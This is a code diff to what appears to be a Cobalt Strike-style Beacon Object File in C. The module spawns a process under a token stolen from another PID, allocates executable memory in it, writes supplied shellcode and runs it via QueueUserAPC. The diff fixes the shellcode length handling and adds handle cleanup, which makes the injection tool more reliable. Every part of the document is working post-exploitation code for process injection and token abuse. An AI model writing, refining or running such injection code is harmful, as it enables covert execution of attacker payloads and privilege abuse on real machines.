@@ -19,13 +19,12 @@ void go(char * args, int len) {
     int pid;
     char * processName;
     unsigned char * shellcode;
-    SIZE_T shellcode_len;
+    int sc_len;
 
     BeaconDataParse(&parser, args, len);
     pid = BeaconDataInt(&parser);
     processName = BeaconDataExtract(&parser, NULL);
-    shellcode_len = BeaconDataLength(&parser);
-    shellcode = BeaconDataExtract(&parser, NULL);
+    shellcode = (unsigned char *)BeaconDataExtract(&parser, &sc_len);
 
     HANDLE hProcess = NULL;
     HANDLE hToken = NULL;
@@ -79,10 +78,12 @@ void go(char * args, int len) {
     BeaconPrintf(CALLBACK_OUTPUT, "[+] Spawned %s at PID %d with token from PID %d",
         processName, pi.dwProcessId, pid);
 
-    remoteAddr = KERNEL32$VirtualAllocEx(pi.hProcess, NULL, shellcode_len,
+    remoteAddr = KERNEL32$VirtualAllocEx(pi.hProcess, NULL, (SIZE_T)sc_len,
         MEM_COMMIT, PAGE_EXECUTE_READ);
     if (remoteAddr == NULL) {
         BeaconPrintf(CALLBACK_ERROR, "[!] Failed to allocate memory in PID %d", pi.dwProcessId);
+        KERNEL32$CloseHandle(pi.hThread);
+        KERNEL32$CloseHandle(pi.hProcess);
         KERNEL32$CloseHandle(hDupToken);
         KERNEL32$CloseHandle(hToken);
         KERNEL32$CloseHandle(hProcess);
@@ -90,8 +91,10 @@ void go(char * args, int len) {
     }
 
     if (!KERNEL32$WriteProcessMemory(pi.hProcess, remoteAddr, (LPCVOID)shellcode,
-            shellcode_len, &bytesWritten)) {
+            (SIZE_T)sc_len, &bytesWritten)) {
         BeaconPrintf(CALLBACK_ERROR, "[!] Failed to write shellcode to PID %d", pi.dwProcessId);
+        KERNEL32$CloseHandle(pi.hThread);
+        KERNEL32$CloseHandle(pi.hProcess);
         KERNEL32$CloseHandle(hDupToken);
         KERNEL32$CloseHandle(hToken);
         KERNEL32$CloseHandle(hProcess);
@@ -100,6 +103,8 @@ void go(char * args, int len) {
 
     if (!KERNEL32$QueueUserAPC((PAPCFUNC)remoteAddr, pi.hThread, (ULONG_PTR)NULL)) {
         BeaconPrintf(CALLBACK_ERROR, "[!] Failed to queue APC in PID %d", pi.dwProcessId);
+        KERNEL32$CloseHandle(pi.hThread);
+        KERNEL32$CloseHandle(pi.hProcess);
         KERNEL32$CloseHandle(hDupToken);
         KERNEL32$CloseHandle(hToken);
         KERNEL32$CloseHandle(hProcess);
@@ -110,8 +115,10 @@ void go(char * args, int len) {
 
     BeaconPrintf(CALLBACK_OUTPUT,
         "[+] Injected %d bytes and resumed thread in PID %d",
-        (int)shellcode_len, pi.dwProcessId);
+        sc_len, pi.dwProcessId);
 
+    KERNEL32$CloseHandle(pi.hThread);
+    KERNEL32$CloseHandle(pi.hProcess);
     KERNEL32$CloseHandle(hDupToken);
     KERNEL32$CloseHandle(hToken);
     KERNEL32$CloseHandle(hProcess);
